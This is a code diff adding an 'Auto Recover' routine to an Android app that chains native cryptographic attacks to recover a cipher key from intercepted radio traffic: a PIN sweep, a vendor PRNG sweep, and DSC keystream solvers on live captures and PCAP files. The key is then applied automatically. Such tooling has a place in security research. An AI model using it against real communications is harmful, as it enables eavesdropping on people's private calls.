@@ -1312,6 +1312,131 @@ class DeDectiveViewModel(application: Application) : AndroidViewModel(applicatio
         }
     }
 
+    fun runAutoRecover() {
+        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
+        val s = _uiState.value
+        recoveryJob?.cancel()
+        _uiState.update {
+            it.copy(
+                recoveryBusy = true,
+                recoveredCkHex = "",
+                recoveryOutput = "",
+                recoveryStatus = "Auto Recover: checking available inputs..."
+            )
+        }
+        recoveryJob = viewModelScope.launch {
+            val tried = mutableListOf<String>()
+            var matchedStatus: String? = null
+            var matchedOutput = ""
+            var matchedCk = ""
+
+            val hasAuth = s.recoveryRsAuthHex.trim().length == 16 &&
+                s.recoveryRandFHex.trim().length == 16 &&
+                s.recoveryRes1Hex.trim().length == 8
+
+            // 1. Fast 4-digit PIN sweep (if RS_pairing + auth fields present)
+            if (hasAuth && s.recoveryRsPairHex.trim().length == 16) {
+                tried += "PIN Sweep"
+                _uiState.update { it.copy(recoveryStatus = "Auto Recover [1/4]: 4-digit PIN sweep...") }
+                val res = withContext(Dispatchers.Default) {
+                    NativeCryptoAttack.nativePinSweep(
+                        s.recoveryRsPairHex,
+                        s.recoveryRsAuthHex,
+                        s.recoveryRandFHex,
+                        s.recoveryRes1Hex
+                    )
+                }
+                val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
+                if (res != null && ck.isNotEmpty()) {
+                    matchedStatus = "Auto Recover: PIN sweep matched & key applied"
+                    matchedOutput = res
+                    matchedCk = ck
+                }
+            }
+
+            // 2. OpenMP vendor_A_PRNG sweep (if PIN/AC + auth fields present)
+            if (matchedCk.isEmpty() && hasAuth && s.recoveryPinOrAc.isNotBlank()) {
+                tried += "PRNG Sweep"
+                _uiState.update { it.copy(recoveryStatus = "Auto Recover [2/4]: vendor_A_PRNG sweep...") }
+                val res = withContext(Dispatchers.Default) {
+                    NativeCryptoAttack.nativePrngSweep(
+                        s.recoveryPinOrAc,
+                        s.recoveryRsAuthHex,
+                        s.recoveryRandFHex,
+                        s.recoveryRes1Hex
+                    )
+                }
+                val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
+                if (res != null && ck.isNotEmpty()) {
+                    matchedStatus = "Auto Recover: vendor_A_PRNG matched & key applied"
+                    matchedOutput = res
+                    matchedCk = ck
+                }
+            }
+
+            // 3. DSC Keystream solver on live captured B-fields
+            val liveKs = File(exportsDir(), "live_ks.bin")
+            if (matchedCk.isEmpty() && liveKs.exists() && liveKs.length() > 0L) {
+                tried += "Live DSC Solver"
+                _uiState.update { it.copy(recoveryStatus = "Auto Recover [3/4]: DSC solver on live buffer...") }
+                val res = withContext(Dispatchers.Default) {
+                    NativeCryptoAttack.nativeSolveDscFile(liveKs.absolutePath)
+                }
+                if (res != null && res.length == 16) {
+                    matchedStatus = "Auto Recover: Live DSC key recovered & applied"
+                    matchedOutput = "CK:$res (live_ks.bin)"
+                    matchedCk = res
+                }
+            }
+
+            // 4. DSC Keystream solver on recorded PCAP
+            val pcapFile = File(exportsDir(), s.pcapPath.ifBlank { "capture.pcap" })
+            if (matchedCk.isEmpty() && pcapFile.exists() && pcapFile.length() > 24L) {
+                tried += "PCAP DSC Solver"
+                _uiState.update { it.copy(recoveryStatus = "Auto Recover [4/4]: extracting & solving from PCAP...") }
+                val tmpKs = File(exportsDir(), "auto_pcap_ks.bin")
+                val res = withContext(Dispatchers.Default) {
+                    val count = NativeCryptoAttack.nativeExtractSilenceKsFromPcap(
+                        pcapFile.absolutePath,
+                        tmpKs.absolutePath
+                    )
+                    if (count > 0) NativeCryptoAttack.nativeSolveDscFile(tmpKs.absolutePath) else null
+                }
+                if (res != null && res.length == 16) {
+                    matchedStatus = "Auto Recover: PCAP DSC key recovered & applied"
+                    matchedOutput = "CK:$res (${pcapFile.name})"
+                    matchedCk = res
+                }
+            }
+
+            if (matchedCk.isNotEmpty()) {
+                _uiState.update {
+                    it.copy(
+                        recoveryBusy = false,
+                        recoveryStatus = matchedStatus ?: "Auto Recover: key found & applied",
+                        recoveryOutput = matchedOutput,
+                        recoveredCkHex = matchedCk
+                    )
+                }
+                applyRecoveredKey()
+            } else {
+                val summary = if (tried.isEmpty()) {
+                    "Auto Recover: no inputs available (capture encrypted B-fields, record PCAP, or enter auth fields)"
+                } else {
+                    "Auto Recover: no key found (tried: ${tried.joinToString(", ")})"
+                }
+                _uiState.update {
+                    it.copy(
+                        recoveryBusy = false,
+                        recoveryStatus = summary,
+                        recoveryOutput = "",
+                        recoveredCkHex = ""
+                    )
+                }
+            }
+        }
+    }
+
     override fun onCleared() {
         recoveryJob?.cancel()
         playbackJob?.cancel()
